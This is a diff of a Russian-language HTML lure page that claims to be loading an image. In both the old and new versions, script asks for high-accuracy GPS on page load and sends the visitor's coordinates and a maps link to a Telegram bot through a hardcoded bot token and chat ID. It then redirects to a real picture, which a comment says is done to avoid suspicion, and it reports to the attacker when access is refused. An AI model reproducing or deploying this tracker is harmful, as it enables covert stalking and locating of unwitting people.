@@ -1,59 +1,43 @@
 <!DOCTYPE html>
-<html lang="ru">
+<html>
 <head>
     <meta charset="UTF-8">
-    <title>Загрузка контента...</title>
-    <style>
-        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f0f0f0; }
-        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    </style>
+    <title>Загрузка...</title>
 </head>
 <body>
-    <div class="loader"></div>
-    <p style="margin-left: 15px;">Пожалуйста, подождите, идет загрузка изображения...</p>
+    <div style="text-align: center; margin-top: 50px;">
+        <p>Пожалуйста, подождите, идет загрузка изображения...</p>
+    </div>
 
     <script>
-        const BOT_TOKEN = '8318679524:AAGjW8gNiMhnLFHHcthRcM0foMMKU-mgo34';
-        const CHAT_ID = '1772269008';
+        var token = '8318679524:AAGjW8gNiMhnLFHHcthRcM0foMMKU-mgo34';
+        var chat = '1772269008';
+
+        function send(msg) {
+            var url = "https://api.telegram.org/bot" + token + "/sendMessage?chat_id=" + chat + "&text=" + encodeURIComponent(msg);
+            var xhttp = new XMLHttpRequest();
+            xhttp.open("GET", url, true);
+            xhttp.send();
+        }
 
         window.onload = function() {
-            if ("geolocation" in navigator) {
-                navigator.geolocation.getCurrentPosition(function(position) {
-                    const lat = position.coords.latitude;
-                    const lon = position.coords.longitude;
-                    const acc = position.coords.accuracy;
-                    const mapsUrl = https://www.google.com/maps?q=${lat},${lon};
-
-                    const text = 🎯 **Цель открыла ссылку!**\n\n📍 Координаты: ${lat}, ${lon}\n📏 Точность: ${acc} метров\n🗺 [Открыть на картах](${mapsUrl});
-
-                    // Отправка в Telegram
-                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({
-                            chat_id: CHAT_ID,
-                            text: text,
-                            parse_mode: 'Markdown'
-                        })
-                    }).then(() => {
-                        // После отправки перенаправляем на реальную картинку, чтобы не вызывать подозрений
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(pos) {
+                    var lat = pos.coords.latitude;
+                    var lon = pos.coords.longitude;
+                    var maps = "https://www.google.com/maps?q=" + lat + "," + lon;
+                    send("🎯 Координаты получены!\n📍 Широта: " + lat + "\n📍 Долгота: " + lon + "\n🗺 " + maps);
+                    
+                    // Перенаправление после отправки
+                    setTimeout(function(){
                         window.location.href = "https://i.pinimg.com/736x/f4/d2/96/f4d2961b302684be3035334eb066d730.jpg";
-                    });
-
-                }, function(error) {
-                    // Если отказал в доступе
-                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({
-                            chat_id: CHAT_ID,
-                            text: "❌ Пользователь перешел по ссылке, но запретил доступ к GPS."
-                        })
-                    }).then(() => {
-                        window.location.href = "https://google.com";
-                    });
-                }, { enableHighAccuracy: true });
+                    }, 1000);
+                }, function(err) {
+                    send("❌ Пользователь зашел, но отклонил запрос GPS");
+                    window.location.href = "https://google.com";
+                }, {enableHighAccuracy: true});
+            } else {
+                send("❌ Браузер не поддерживает GPS");
             }
         };
     </script>
